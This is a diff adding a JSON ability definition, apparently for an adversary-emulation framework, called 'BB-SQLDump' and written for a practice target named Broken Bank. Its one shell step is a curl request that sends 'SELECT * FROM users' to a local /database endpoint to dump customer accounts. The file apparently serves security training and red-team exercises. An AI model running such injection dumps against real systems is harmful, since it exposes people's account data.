@@ -1,0 +1,54 @@
+﻿{
+    "ability_id":  "0b30ea38-51ae-4b98-8b37-d2a3b33d5082",
+    "tactic":  "collection",
+    "technique_name":  "Exploit Public-Facing Application",
+    "technique_id":  "T1190",
+    "name":  "BB-SQLDump",
+    "description":  "SQL injection via /database to dump full customer account database [Ability created for Broken Bank]",
+    "executors":  [
+                      {
+                          "name":  "sh",
+                          "platform":  "linux",
+                          "command":  "curl -s \u0027http://localhost:8888/database?query=SELECT%20*%20FROM%20users\u0027",
+                          "code":  null,
+                          "language":  null,
+                          "build_target":  null,
+                          "payloads":  [
+
+                                       ],
+                          "uploads":  [
+
+                                      ],
+                          "timeout":  60,
+                          "parsers":  [
+
+                                      ],
+                          "cleanup":  [
+
+                                      ],
+                          "variations":  [
+
+                                         ],
+                          "additional_info":  {
+
+                                              }
+                      }
+                  ],
+    "requirements":  [
+
+                     ],
+    "privilege":  "",
+    "repeatable":  false,
+    "buckets":  [
+                    "collection"
+                ],
+    "additional_info":  {
+
+                        },
+    "access":  {
+
+               },
+    "singleton":  false,
+    "plugin":  "",
+    "delete_payload":  true
+}
